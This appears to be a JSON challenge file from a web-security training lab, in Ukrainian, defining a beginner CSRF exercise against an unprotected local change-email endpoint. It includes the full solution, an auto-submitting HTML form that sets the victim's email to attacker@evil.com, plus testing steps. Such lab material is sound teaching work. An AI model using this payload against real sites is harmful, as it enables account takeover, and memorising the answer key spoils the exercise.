@@ -1,0 +1,33 @@
+{
+  "id": "csrf-basic",
+  "title": "CSRF: Зміна Email без відома користувача",
+  "description": "Створіть CSRF експлойт для зміни email адреси жертви",
+  "difficulty": "Початковий",
+  "category": "Cross-Site Request Forgery",
+  "task": "Додаток дозволяє змінювати email адресу. Створіть HTML сторінку, яка автоматично змінить email жертви на ваш, коли вона відвідає вашу сторінку.",
+  "goal": "Створити функціонуючу CSRF атаку, яка змінює email користувача",
+  "hint": "Вам потрібно створити форму, яка автоматично відправляється при завантаженні сторінки. Використайте hidden inputs для параметрів та JavaScript для автоматичної відправки.",
+  "solution_approach": "Створіть HTML з формою та автоматичною відправкою через JavaScript",
+  "validation": {
+    "type": "csrf_success",
+    "check": "email_changed",
+    "original_email": "victim@example.com",
+    "new_email": "attacker@evil.com"
+  },
+  "vulnerable_endpoint": {
+    "url": "/change-email",
+    "method": "POST",
+    "parameters": ["email"],
+    "protection": "none"
+  },
+  "solution_template": {
+    "html": "<html>\n  <body>\n    <form id='csrf' action='http://localhost:8000/change-email' method='POST'>\n      <input type='hidden' name='email' value='attacker@evil.com'>\n    </form>\n    <script>document.getElementById('csrf').submit();</script>\n  </body>\n</html>",
+    "explanation": "Ця форма автоматично відправляється при завантаженні сторінки"
+  },
+  "testing_steps": [
+    "1. Увійдіть в додаток як жертва",
+    "2. Відкрийте вашу шкідливу HTML сторінку в новій вкладці",
+    "3. Перевірте, чи змінився email у профілі",
+    "4. Якщо так - атака успішна!"
+  ]
+}
